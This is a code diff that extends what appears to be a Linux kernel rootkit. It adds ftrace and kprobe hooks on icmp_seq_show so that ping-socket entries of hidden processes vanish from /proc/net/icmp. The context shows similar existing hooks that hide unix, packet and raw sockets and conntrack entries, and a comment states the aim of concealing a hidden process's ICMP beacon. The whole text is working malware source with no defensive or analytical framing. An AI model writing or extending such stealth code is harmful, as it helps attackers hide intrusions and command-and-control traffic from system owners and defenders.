@@ -917,6 +917,7 @@ static notrace asmlinkage long hooked_inet_bind32(const struct pt_regs *regs)
 static asmlinkage long (*orig_unix_seq_show)(struct seq_file *seq, void *v);
 static asmlinkage long (*orig_packet_seq_show)(struct seq_file *seq, void *v);
 static asmlinkage long (*orig_raw_seq_show)(struct seq_file *seq, void *v);
+static asmlinkage long (*orig_icmp_seq_show)(struct seq_file *seq, void *v);
 
 /* One bound address, either namespace:
  * - pathname: sun_path[0] != '\0', match the full path and the .cache_
@@ -1063,6 +1064,20 @@ static notrace asmlinkage long hooked_raw_seq_show(struct seq_file *seq,
         return 0;
     return orig_raw_seq_show(seq, v);
 }
+/* KP-P3: /proc/net/icmp lists ping sockets (SOCK_RAW and the
+ * unprivileged SOCK_DGRAM ICMP kind). A hidden process running an ICMP
+ * beacon would leak there. Same inode test, same contract. */
+static notrace asmlinkage long hooked_icmp_seq_show(struct seq_file *seq,
+                                                    void *v)
+{
+    struct sock *sk = v;
+
+    if (v == SEQ_START_TOKEN || !sk || (unsigned long)sk < PAGE_SIZE)
+        return orig_icmp_seq_show(seq, v);
+    if (packet_sock_hidden(sk))
+        return 0;
+    return orig_icmp_seq_show(seq, v);
+}
 
 #if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
 static struct ftrace_hook hooks[] = {
@@ -1080,6 +1095,8 @@ static struct ftrace_hook hooks[] = {
     HOOK("packet_seq_show", hooked_packet_seq_show, &orig_packet_seq_show),
     /* KP-P2: SOCK_RAW rows vanish from /proc/net/raw (one cb for v4+v6). */
     HOOK("raw_seq_show", hooked_raw_seq_show, &orig_raw_seq_show),
+    /* KP-P3: ping-socket rows vanish from /proc/net/icmp. */
+    HOOK("icmp_seq_show", hooked_icmp_seq_show, &orig_icmp_seq_show),
 };
 #else
 /* v8.8 (N1): <4.17 kprobe NCH_KPRE backend.
@@ -1249,6 +1266,17 @@ static int hook_packet_seq_show_kp(struct pt_regs *regs)
     return packet_sock_hidden(sk) ? NCH_HIDE_ZERO : 0;
 }
 static int hook_raw_seq_show_kp(struct pt_regs *regs)
+{
+    void *v = (void *)regs->dx;
+    struct sock *sk = v;
+
+    if (!v || v == SEQ_START_TOKEN || (unsigned long)v == 1UL ||
+        (unsigned long)v < PAGE_SIZE)
+        return 0;
+    return packet_sock_hidden(sk) ? NCH_HIDE_ZERO : 0;
+}
+/* KP-P3 kprobe backend: icmp_seq_show(seq, v) — v in dx. */
+static int hook_icmp_seq_show_kp(struct pt_regs *regs)
 {
     void *v = (void *)regs->dx;
     struct sock *sk = v;
@@ -1436,6 +1464,7 @@ static struct ftrace_hook hooks[] = {
     HOOK("unix_seq_show", hook_unix_seq_show_kp, NULL),
     HOOK("packet_seq_show", hook_packet_seq_show_kp, NULL),
     HOOK("raw_seq_show", hook_raw_seq_show_kp, NULL),
+    HOOK("icmp_seq_show", hook_icmp_seq_show_kp, NULL),
     HOOK("sys_bind", hook_inet_bind_kp, NULL),
     HOOK("tpacket_rcv", hook_tpacket_rcv_kp, NULL),
     KHOOK_KRET("ctnetlink_dump_table", ctnetlink_dump_entry, ctnetlink_dump_ret,
